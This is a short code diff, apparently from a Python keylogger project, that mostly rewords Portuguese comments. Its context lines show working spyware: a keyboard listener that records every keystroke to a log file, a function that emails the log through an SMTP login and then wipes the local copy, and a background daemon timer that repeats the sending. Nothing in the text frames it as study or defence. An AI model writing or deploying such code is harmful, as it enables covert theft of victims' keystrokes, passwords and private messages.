@@ -48,7 +48,6 @@ def on_press(key):
             else:
                 f.write(f"[{key}] ")
 
-
 def send_email():
     if os.path.exists(keyloggerlog) and os.path.getsize(keyloggerlog) > 0:
         with open(keyloggerlog, "r", encoding="utf-8") as f:
@@ -68,19 +67,19 @@ def send_email():
                 servidor.login(user, password)
                 servidor.send_message(msg)
 
-            # Limpa o arquivo local após o envio bem-sucedido
+            #apaga o arquivo local após o envio com sucesso
             open(keyloggerlog, "w").close()
 
         except Exception as e:
             print(f"Erro ao enviar e-mail: {e}")
 
-    # Agenda a próxima execução em segundo plano
+    #inicia a próxima execução em segundo plano
     timer = Timer(sleep, send_email)
     timer.daemon = True
     timer.start()
 
 
-#inicia o ciclo de envio em segundo plano ANTES de travar o script no listener
+#inicia o ciclo de envio em segundo plano antes de travar o script no listener
 send_email()
 
 with keyboard.Listener(on_press=on_press) as listener:
